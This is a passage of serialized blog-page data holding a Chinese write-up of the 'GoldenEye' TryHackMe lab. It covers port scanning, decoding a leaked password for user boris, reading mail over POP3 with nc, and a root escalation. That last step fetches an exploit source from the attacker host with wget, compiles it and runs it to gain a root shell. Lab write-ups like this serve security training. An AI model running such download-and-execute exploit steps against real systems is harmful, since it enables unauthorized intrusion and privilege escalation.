10.17.5.121:8888/cc.c\n--2024-11-18 06:13:27--  http://10.17.5.121:8888/cc.c\nConnecting to 10.17.5.121:8888... connected.\nHTTP request sent, awaiting response... 200 OK\nLength: 5120 (5.0K) [text/x-csrc]\nSaving to: 'cc.c'\n\n100%[==========================================================================>] 5,120       --.-K/s   in 0s\n\n2024-11-18 06:13:27 (29.3 MB/s) - 'cc.c' saved [5120/5120]\n\nwww-data@ubuntu:/tmp$ cc cc.c -o c\ncc.c:94:1: warning: control may reach end of non-void function [-Wreturn-type]\n}\n^\ncc.c:106:12: warning: implicit declaration of function 'unshare' is invalid in C99 [-Wimplicit-function-declaration]\n        if(unshare(CLONE_NEWUSER) != 0)\n           ^\ncc.c:111:17: warning: implicit declaration of function 'clone' is invalid in C99 [-Wimplicit-function-declaration]\n                clone(child_exec, child_stack + (1024*1024), clone_flags, NULL);\n                ^\ncc.c:117:13: warning: implicit declaration of function 'waitpid' is invalid in C99 [-Wimplicit-function-declaration]\n            waitpid(pid, &#x26;status, 0);\n            ^\ncc.c:127:5: warning: implicit declaration of function 'wait' is invalid in C99 [-Wimplicit-function-declaration]\n    wait(NULL);\n    ^\n5 warnings generated.\nwww-data@ubuntu:/tmp$ ./c\nspawning threads\nmount #1\nmount #2\nchild threads done\n/etc/ld.so.preload created\ncreating shared library\n\u003C/code>\u003C/pre>\n\u003Cpre>\u003Ccode>child threads done\n/etc/ld.so.preload created\ncreating shared library\n# id\nuid=0(root) gid=0(root) groups=0(root),33(www-data)\n# find / -name *flag* 2>/dev/null\n\u003C/code>\u003C/pre>\n\u003Ch2 id=\"知识点回顾\">知识点回顾\u003Ca class=\"heading-anchor\" aria-label=\"定位到此小节\" href=\"#知识点回顾\">#\u003C/a>\u003C/h2>\n\u003Ch2 id=\"总结\">总结\u003Ca class=\"heading-anchor\" aria-label=\"定位到此小节\" href=\"#总结\">#\u003C/a>\u003C/h2>",headings:[{id:"题目描述",text:"题目描述",depth:2},{id:"基本信息",text:"基本信息",depth:2},{id:"信息搜集",text:"信息搜集",depth:2},{id:"端口扫描",text:"端口扫描",depth:3},{id:"路径枚举",text:"路径枚举",depth:3},{id:"漏洞发现",text:"漏洞发现",depth:2},{id:"pop命令",text:"pop命令",depth:2},{id:"漏洞利用",text:"漏洞利用",depth:2},{id:"webshell",text:"webshell",depth:2},{id:"usershell",text:"usershell",depth:2},{id:"rootshell",text:"rootshell",depth:2},{id:"知识点回顾",text:"知识点回顾",depth:2},{id:"总结",text:"总结",depth:2}],newerPost:{title:"未授权用户文件上传漏洞",url:"/posts/2024/%E6%9C%AA%E6%8E%88%E6%9D%83%E7%94%A8%E6%88%B7%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0%E6%BC%8F%E6%B4%9E/"},olderPost:{title:"lantern",url:"/posts/2024/lantern/"}},uses:{params:["slug"]}}],
+							data: [null,{type:"data",data:{post:{id:"2024/goldeneye",year:"2024",slug:"goldeneye",segments:["2024","goldeneye"],url:"/posts/2024/goldeneye/",title:"GoldenEye",description:"GoldenEye 靶场记录，整理信息泄露、邮箱服务枚举、Web 入口发现和提权过程。",author:"felix",pubDatetime:"2024-11-17T16:00:00.000Z",modDatetime:null,tags:["靶场","THM"],featured:false,draft:false,category:"lab",readingMinutes:1,wordCount:95,coverImage:"/assets/img/Pasted%20image%2020241118205552.png",canonicalURL:void 0},html:"\u003Ch2 id=\"题目描述\">\u003Ca class=\"heading-anchor\" aria-label=\"复制本节链接\" title=\"复制本节链接\" data-heading-marker=\"##\" href=\"#题目描述\">\u003Cspan data-glyph=\"marker\" aria-hidden=\"true\">##\u003C/span>\u003Cspan data-glyph=\"check\" aria-hidden=\"true\">✓\u003C/span>\u003C/a>题目描述\u003C/h2>\n\u003Cblockquote>\n\u003Cp>难度：\n描述：\n前置条件：\u003C/p>\n\u003C/blockquote>\n\u003Chr>\n\u003Ch2 id=\"基本信息\">\u003Ca class=\"heading-anchor\" aria-label=\"复制本节链接\" title=\"复制本节链接\" data-heading-marker=\"##\" href=\"#基本信息\">\u003Cspan data-glyph=\"marker\" aria-hidden=\"true\">##\u003C/span>\u003Cspan data-glyph=\"check\" aria-hidden=\"true\">✓\u003C/span>\u003C/a>基本信息\u003C/h2>\n\u003Cdiv class=\"table-scroll\">\u003Ctable class=\"article-table\">\n\u003Cthead>\n\u003Ctr>\n\u003Cth>🚀\u003C/th>\n\u003Cth>本地机器信息\u003C/th>\n\u003Cth>目标机器信息\u003C/th>\n\u003C/tr>\n\u003C/thead>\n\u003Ctbody>\n\u003Ctr>\n\u003Ctd>IP\u003C/td>\n\u003Ctd>10.17.5.121\u003C/td>\n\u003Ctd>10.10.112.90\u003C/td>\n\u003C/tr>\n\u003Ctr>\n\u003Ctd>OS\u003C/td>\n\u003Ctd>kali\u003C/td>\n\u003Ctd>Linxu\u003C/td>\n\u003C/tr>\n\u003C/tbody>\n\u003C/table>\u003C/div>\n\u003Ch2 id=\"信息搜集\">\u003Ca class=\"heading-anchor\" aria-label=\"复制本节链接\" title=\"复制本节链接\" data-heading-marker=\"##\" href=\"#信息搜集\">\u003Cspan data-glyph=\"marker\" aria-hidden=\"true\">##\u003C/span>\u003Cspan data-glyph=\"check\" aria-hidden=\"true\">✓\u003C/span>\u003C/a>信息搜集\u003C/h2>\n\u003Ch3 id=\"端口扫描\">\u003Ca class=\"heading-anchor\" aria-label=\"复制本节链接\" title=\"复制本节链接\" data-heading-marker=\"###\" href=\"#端口扫描\">\u003Cspan data-glyph=\"marker\" aria-hidden=\"true\">###\u003C/span>\u003Cspan data-glyph=\"check\" aria-hidden=\"true\">✓\u003C/span>\u003C/a>端口扫描\u003C/h3>\n\u003Cp>端口信息\u003C/p>\n\u003Cpre class=\"shiki shiki-themes github-light github-dark-dimmed\" style=\"--shiki-light:#24292e;--shiki-dark:#adbac7;--shiki-light-bg:#fff;--shiki-dark-bg:#22272e\" tabindex=\"0\">\u003Ccode class=\"language-text\">\u003Cspan class=\"line\">\u003Cspan>PORT      STATE SERVICE REASON\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>25/tcp    open  smtp    syn-ack\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>80/tcp    open  http    syn-ack\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>55006/tcp open  unknown syn-ack\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>55007/tcp open  unknown syn-ack\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>Read data files from: /usr/bin/../share/nmap\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>Nmap done: 1 IP address (1 host up) scanned in 0.68 seconds\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>|_  Supported Methods: POST OPTIONS GET HEAD\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>|_http-server-header: Apache/2.4.7 (Ubuntu)\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>|_http-title: GoldenEye Primary Admin Server\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>55006/tcp open  ssl/pop3 syn-ack Dovecot pop3d\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>|_pop3-capabilities: CAPA TOP SASL(PLAIN) AUTH-RESP-CODE USER RESP-CODES UIDL PIPELINING\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>| ssl-cert: Subject: commonName=localhost/organizationName=Dovecot mail server/organizationalUnitName=localhost/emailAddress=root@localhost\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>| Issuer: commonName=localhost/organizationName=Dovecot mail server/organizationalUnitName=localhost/emailAddress=root@localhost\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>| Public Key type: rsa\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>| Public Key bits: 2048\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>| Signature Algorithm: sha256WithRSAEncryption\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>| Not valid before: 2018-04-24T03:23:52\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>| Not valid after:  2028-04-23T03:23:52\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>| MD5:   d039 2e71 c76a 2cb3 e694 ec40 7228 ec63\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>| SHA-1: 9d6a 92eb 5f9f e9ba 6cbd dc93 55fa 5754 219b 0b77\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>| -----BEGIN CERTIFICATE-----\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>| MIIDnTCCAoWgAwIBAgIJAOZHv9ZnCiJ+MA0GCSqGSIb3DQEBCwUAMGUxHDAaBgNV\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>| BAoME0RvdmVjb3QgbWFpbCBzZXJ2ZXIxEjAQBgNVBAsMCWxvY2FsaG9zdDESMBAG\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>| A1UEAwwJbG9jYWxob3N0MR0wGwYJKoZIhvcNAQkBFg5yb290QGxvY2FsaG9zdDAe\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>| Fw0xODA0MjQwMzIzNTJaFw0yODA0MjMwMzIzNTJaMGUxHDAaBgNVBAoME0RvdmVj\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>| b3QgbWFpbCBzZXJ2ZXIxEjAQBgNVBAsMCWxvY2FsaG9zdDESMBAGA1UEAwwJbG9j\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>| YWxob3N0MR0wGwYJKoZIhvcNAQkBFg5yb290QGxvY2FsaG9zdDCCASIwDQYJKoZI\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>| hvcNAQEBBQADggEPADCCAQoCggEBAMo64gzxBeOvt+rgUQncWU2OJESGR5YJ9Mcd\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>| h0nF6m0o+zXwvkSx+SW5I3I/mpJugQfsc2lW4txo3xoAbvVgc2kpkkna8ojodTS3\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>| iUyKXwN3y2KG/jyBcrH+rZcs5FIpt5tDB/F1Uj0cdAUZ+J/v2NEw1w+KjlX2D0Zr\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>| xpgnJszmEMJ3DxNBc8+JiROMT7V8iYu9/Cd8ulAdS8lSPFE+M9/gZBsRbzRWD3D/\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>| OtDaPzBTlb6es4NfrfPBanD7zc8hwNL5AypUG/dUhn3k3rjUNplIlVD1lSesI+wM\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>| 9bIIVo3IFQEqiNnTdFVz4+EOr8hI7SBzsXTOrxtH23NQ6MrGbLUCAwEAAaNQME4w\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>| HQYDVR0OBBYEFFGO3VTitI69jNHsQzOz/7wwmdfaMB8GA1UdIwQYMBaAFFGO3VTi\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>| tI69jNHsQzOz/7wwmdfaMAwGA1UdEwQFMAMBAf8wDQYJKoZIhvcNAQELBQADggEB\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>| AMm4cTA4oSLGXG+wwiJWD/2UjXta7XAAzXofrDfkRmjyPhMTsuwzfUbU+hHsVjCi\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>| CsjV6LkVxedX4+EQZ+wSa6lXdn/0xlNOk5VpMjYkvff0ODTGTmRrKgZV3L7K/p45\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>| FI1/vD6ziNUlaTzKFPkmW59oGkdXfdJ06Y7uo7WQALn2FI2ZKecDSK0LonWnA61a\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>| +gXFctOYRnyMtwiaU2+U49O8/vSDzcyF0wD5ltydCAqCdMTeeo+9DNa2u2IOZ4so\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>| yPyR+bfnTC45hue/yiyOfzDkBeCGBqXFYcox+EUm0CPESYYNk1siFjjDVUNjPGmm\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>| e1/vPH7tRtldZFSfflyHUsA=\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>|_-----END CERTIFICATE-----\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>|_ssl-date: TLS randomness does not represent time\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>55007/tcp open  pop3     syn-ack Dovecot pop3d\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>|_pop3-capabilities: CAPA AUTH-RESP-CODE USER RESP-CODES TOP SASL(PLAIN) STLS PIPELINING UIDL\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>| ssl-cert: Subject: commonName=localhost/organizationName=Dovecot mail server/organizationalUnitName=localhost/emailAddress=root@localhost\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>| Issuer: commonName=localhost/organizationName=Dovecot mail server/organizationalUnitName=localhost/emailAddress=root@localhost\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>| Public Key type: rsa\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>| Public Key bits: 2048\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>| Signature Algorithm: sha256WithRSAEncryption\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>| Not valid before: 2018-04-24T03:23:52\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>| Not valid after:  2028-04-23T03:23:52\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>| MD5:   d039 2e71 c76a 2cb3 e694 ec40 7228 ec63\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>| SHA-1: 9d6a 92eb 5f9f e9ba 6cbd dc93 55fa 5754 219b 0b77\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>| -----BEGIN CERTIFICATE-----\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>| MIIDnTCCAoWgAwIBAgIJAOZHv9ZnCiJ+MA0GCSqGSIb3DQEBCwUAMGUxHDAaBgNV\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>| BAoME0RvdmVjb3QgbWFpbCBzZXJ2ZXIxEjAQBgNVBAsMCWxvY2FsaG9zdDESMBAG\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>| A1UEAwwJbG9jYWxob3N0MR0wGwYJKoZIhvcNAQkBFg5yb290QGxvY2FsaG9zdDAe\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>| Fw0xODA0MjQwMzIzNTJaFw0yODA0MjMwMzIzNTJaMGUxHDAaBgNVBAoME0RvdmVj\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>| b3QgbWFpbCBzZXJ2ZXIxEjAQBgNVBAsMCWxvY2FsaG9zdDESMBAGA1UEAwwJbG9j\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>| YWxob3N0MR0wGwYJKoZIhvcNAQkBFg5yb290QGxvY2FsaG9zdDCCASIwDQYJKoZI\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>| hvcNAQEBBQADggEPADCCAQoCggEBAMo64gzxBeOvt+rgUQncWU2OJESGR5YJ9Mcd\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>| h0nF6m0o+zXwvkSx+SW5I3I/mpJugQfsc2lW4txo3xoAbvVgc2kpkkna8ojodTS3\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>| iUyKXwN3y2KG/jyBcrH+rZcs5FIpt5tDB/F1Uj0cdAUZ+J/v2NEw1w+KjlX2D0Zr\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>| xpgnJszmEMJ3DxNBc8+JiROMT7V8iYu9/Cd8ulAdS8lSPFE+M9/gZBsRbzRWD3D/\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>| OtDaPzBTlb6es4NfrfPBanD7zc8hwNL5AypUG/dUhn3k3rjUNplIlVD1lSesI+wM\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>| 9bIIVo3IFQEqiNnTdFVz4+EOr8hI7SBzsXTOrxtH23NQ6MrGbLUCAwEAAaNQME4w\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>| HQYDVR0OBBYEFFGO3VTitI69jNHsQzOz/7wwmdfaMB8GA1UdIwQYMBaAFFGO3VTi\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>| tI69jNHsQzOz/7wwmdfaMAwGA1UdEwQFMAMBAf8wDQYJKoZIhvcNAQELBQADggEB\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>| AMm4cTA4oSLGXG+wwiJWD/2UjXta7XAAzXofrDfkRmjyPhMTsuwzfUbU+hHsVjCi\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>| CsjV6LkVxedX4+EQZ+wSa6lXdn/0xlNOk5VpMjYkvff0ODTGTmRrKgZV3L7K/p45\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>| FI1/vD6ziNUlaTzKFPkmW59oGkdXfdJ06Y7uo7WQALn2FI2ZKecDSK0LonWnA61a\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>| +gXFctOYRnyMtwiaU2+U49O8/vSDzcyF0wD5ltydCAqCdMTeeo+9DNa2u2IOZ4so\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>| yPyR+bfnTC45hue/yiyOfzDkBeCGBqXFYcox+EUm0CPESYYNk1siFjjDVUNjPGmm\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>| e1/vPH7tRtldZFSfflyHUsA=\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>|_-----END CERTIFICATE-----\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>|_ssl-date: TLS randomness does not represent time\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>NSE: Script Post-scanning.\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>NSE: Starting runlevel 1 (of 3) scan.\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>Initiating NSE at 20:38\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>Completed NSE at 20:38, 0.00s elapsed\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>NSE: Starting runlevel 2 (of 3) scan.\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>Initiating NSE at 20:38\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>Completed NSE at 20:38, 0.00s elapsed\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>NSE: Starting runlevel 3 (of 3) scan.\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>Initiating NSE at 20:38\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>Completed NSE at 20:38, 0.00s elapsed\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>Read data files from: /usr/bin/../share/nmap\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>Nmap done: 1 IP address (1 host up) scanned in 42.11 seconds\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>\u003C/span>\u003C/span>\u003C/code>\u003C/pre>\n\u003Ch3 id=\"路径枚举\">\u003Ca class=\"heading-anchor\" aria-label=\"复制本节链接\" title=\"复制本节链接\" data-heading-marker=\"###\" href=\"#路径枚举\">\u003Cspan data-glyph=\"marker\" aria-hidden=\"true\">###\u003C/span>\u003Cspan data-glyph=\"check\" aria-hidden=\"true\">✓\u003C/span>\u003C/a>路径枚举\u003C/h3>\n\u003Cp>信息泄露\n\u003Ccode>Boris\u003C/code>\u003C/p>\n\u003Cpre class=\"shiki shiki-themes github-light github-dark-dimmed\" style=\"--shiki-light:#24292e;--shiki-dark:#adbac7;--shiki-light-bg:#fff;--shiki-dark-bg:#22272e\" tabindex=\"0\">\u003Ccode class=\"language-text\">\u003Cspan class=\"line\">\u003Cspan>`&#x26;#73;&#x26;#110;&#x26;#118;&#x26;#105;&#x26;#110;&#x26;#99;&#x26;#105;&#x26;#98;&#x26;#108;&#x26;#101;&#x26;#72;&#x26;#97;&#x26;#99;&#x26;#107;&#x26;#51;&#x26;#114;` 是 **HTML 实体编码**（HTML Character Entities），其中每个 `&#x26;#x;` 表示一个字符的 Unicode 编码。具体来说，这些数字是字符的 Unicode 代码点（十进制表示）。\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>让我们将每个数字转换为对应的字符：\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>1. `&#x26;#73;` = **I**\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>2. `&#x26;#110;` = **n**\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>3. `&#x26;#118;` = **v**\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>4. `&#x26;#105;` = **i**\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>5. `&#x26;#110;` = **n**\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>6. `&#x26;#99;` = **c**\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>7. `&#x26;#105;` = **i**\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>8. `&#x26;#98;` = **b**\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>9. `&#x26;#108;` = **l**\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>10. `&#x26;#101;` = **e**\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>11. `&#x26;#72;` = **H**\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>12. `&#x26;#97;` = **a**\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>13. `&#x26;#99;` = **c**\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>14. `&#x26;#107;` = **k**\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>15. `&#x26;#51;` = **3**\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>16. `&#x26;#114;` = **r**\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>将这些字符拼接起来，得到的字符串是：\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>**\"InvincibleHack3r\"**\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>因此，`&#x26;#73;&#x26;#110;&#x26;#118;&#x26;#105;&#x26;#110;&#x26;#99;&#x26;#105;&#x26;#98;&#x26;#108;&#x26;#101;&#x26;#72;&#x26;#97;&#x26;#99;&#x26;#107;&#x26;#51;&#x26;#114;` 是 **\"InvincibleHack3r\"** 的 HTML 实体编码。\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>这是一种通过使用数字编码（Unicode 代码点）来表示文本字符的方式，通常用于防止 HTML 中的特殊字符被浏览器错误解析或显示。\u003C/span>\u003C/span>\u003C/code>\u003C/pre>\n\u003Ch2 id=\"漏洞发现\">\u003Ca class=\"heading-anchor\" aria-label=\"复制本节链接\" title=\"复制本节链接\" data-heading-marker=\"##\" href=\"#漏洞发现\">\u003Cspan data-glyph=\"marker\" aria-hidden=\"true\">##\u003C/span>\u003Cspan data-glyph=\"check\" aria-hidden=\"true\">✓\u003C/span>\u003C/a>漏洞发现\u003C/h2>\n\u003Cp>凭证\u003C/p>\n\u003Cpre class=\"shiki shiki-themes github-light github-dark-dimmed\" style=\"--shiki-light:#24292e;--shiki-dark:#adbac7;--shiki-light-bg:#fff;--shiki-dark-bg:#22272e\" tabindex=\"0\">\u003Ccode class=\"language-text\">\u003Cspan class=\"line\">\u003Cspan>boris\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>InvincibleHack3r\u003C/span>\u003C/span>\u003C/code>\u003C/pre>\n\u003Cpre class=\"shiki shiki-themes github-light github-dark-dimmed\" style=\"--shiki-light:#24292e;--shiki-dark:#adbac7;--shiki-light-bg:#fff;--shiki-dark-bg:#22272e\" tabindex=\"0\">\u003Ccode class=\"language-text\">\u003Cspan class=\"line\">\u003Cspan>端口 55007\u003C/span>\u003C/span>\u003C/code>\u003C/pre>\n\u003Cpre class=\"shiki shiki-themes github-light github-dark-dimmed\" style=\"--shiki-light:#24292e;--shiki-dark:#adbac7;--shiki-light-bg:#fff;--shiki-dark-bg:#22272e\" tabindex=\"0\">\u003Ccode class=\"language-text\">\u003Cspan class=\"line\">\u003Cspan>Qualified GoldenEye Network Operator Supervisors: \u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>Natalya\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>Boris\u003C/span>\u003C/span>\u003C/code>\u003C/pre>\n\u003Cp>\u003Cimg src=\"/assets/img/Pasted%20image%2020241118205552.png\" alt=\"\" loading=\"lazy\" decoding=\"async\">\nsecret1!\u003C/p>\n\u003Ch2 id=\"pop命令\">\u003Ca class=\"heading-anchor\" aria-label=\"复制本节链接\" title=\"复制本节链接\" data-heading-marker=\"##\" href=\"#pop命令\">\u003Cspan data-glyph=\"marker\" aria-hidden=\"true\">##\u003C/span>\u003Cspan data-glyph=\"check\" aria-hidden=\"true\">✓\u003C/span>\u003C/a>pop命令\u003C/h2>\n\u003Cpre class=\"shiki shiki-themes github-light github-dark-dimmed\" style=\"--shiki-light:#24292e;--shiki-dark:#adbac7;--shiki-light-bg:#fff;--shiki-dark-bg:#22272e\" tabindex=\"0\">\u003Ccode class=\"language-text\">\u003Cspan class=\"line\">\u003Cspan>nc pop.example.com 110\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan># Server: +OK POP3 server ready\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>USER test@example.com\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan># Server: +OK User accepted\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>PASS mysecretpassword\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan># Server: +OK Mailbox locked and ready\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>STAT\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan># Server: +OK 2 3200\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>LIST\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan># Server: +OK 2 messages:\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan># Server: 1 1600\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan># Server: 2 1600\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>RETR 1\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan># Server: (邮件内容)\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>QUIT\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan># Server: +OK Goodbye\u003C/span>\u003C/span>\u003C/code>\u003C/pre>\n\u003Cpre class=\"shiki shiki-themes github-light github-dark-dimmed\" style=\"--shiki-light:#24292e;--shiki-dark:#adbac7;--shiki-light-bg:#fff;--shiki-dark-bg:#22272e\" tabindex=\"0\">\u003Ccode class=\"language-text\">\u003Cspan class=\"line\">\u003Cspan>Return-Path: &#x3C;root@ubuntu>\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>X-Original-To: natalya\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>Delivered-To: natalya@ubuntu\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>Received: from ok (localhost [127.0.0.1])\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>        by ubuntu (Postfix) with ESMTP id D5EDA454B1\u003C/span>\u003C/span>\n\u003Cspan 